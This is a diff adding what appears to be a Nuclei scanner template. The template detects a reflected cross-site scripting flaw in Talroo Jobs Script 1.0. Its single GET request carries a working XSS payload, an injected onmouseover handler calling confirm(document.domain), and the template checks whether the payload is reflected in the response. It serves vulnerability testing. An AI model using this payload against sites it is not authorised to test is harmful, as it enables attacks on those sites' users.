@@ -1,0 +1,22 @@
+id: talroo-jobs-xss
+info:
+  name: Talroo Jobs Script 1.0 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - packetstorm
+  - xss
+  - unauth
+  - talroo
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/index.php?page=jobs&category=1&lrw3e%22onmouseover=%22confirm(document.domain)%22style=%22position:absolute%3bwidth:100%25%3bheight:100%25%3btop:0%3bleft:0%3b%22k1n44=1'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(body, "Talroo Jobs") && contains(body, "confirm(document.domain)")
+    - contains(content_type, "text/html")
+    condition: and
